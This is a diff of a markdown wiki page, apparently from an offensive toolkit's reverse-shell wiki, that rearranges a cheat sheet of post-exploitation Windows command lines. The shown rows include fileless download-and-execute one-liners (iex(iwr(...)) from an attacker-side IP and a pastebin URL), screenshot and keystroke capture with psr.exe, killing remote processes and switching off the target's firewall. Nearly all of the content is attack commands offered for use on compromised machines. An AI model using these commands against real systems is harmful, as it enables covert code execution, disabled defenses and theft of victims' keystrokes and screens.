@@ -18,9 +18,6 @@
 |---|---|
 |systeminfo\|findstr "Host OS Type"|basic target host enumeration|
 |Taskkill /F /IM Python.exe|stop remote process|
-|python -m http.server --bind 192.168.1.72 8080|start webserver in current directory|
-|iex(iwr("http://192.168.1.72/webserver.ps1"))|download cmdlet to target machine and exec (fileless) **(*)**|
-|iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1|download cmdlet to target machine **(*)**|
 |psr.exe /start /output %tmp%\screens.zip /sc 1 /gui 0|start recording target screenshots and keystrokes|
 |psr.exe /stop|To stop recording and create output file (zip). **(\*\*)**| 
 |iex(iwr("https://pastebin.com/raw/L8BVTDV6"))|Capture one desktop screenshot and save to TMP|
@@ -42,8 +39,11 @@
 |cmdline|Description|
 |---|---|
 |cmd /R netsh advfirewall show allprofiles|List of firewall rules|
+|python -m http.server --bind 192.168.1.72 8080|start webserver in current directory|
 |NET SESSION && if %ERRORLEVEL% EQU 0 (netsh advfirewall set allprofiles state off)|Stop remote firewall|
 |cmd /R ipconfig /displaydns \| findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
+|iex(iwr("http://192.168.1.72/webserver.ps1"))|download cmdlet to target machine and exec (fileless)|
+|iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1|download cmdlet to target machine|
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
 <br /><br />
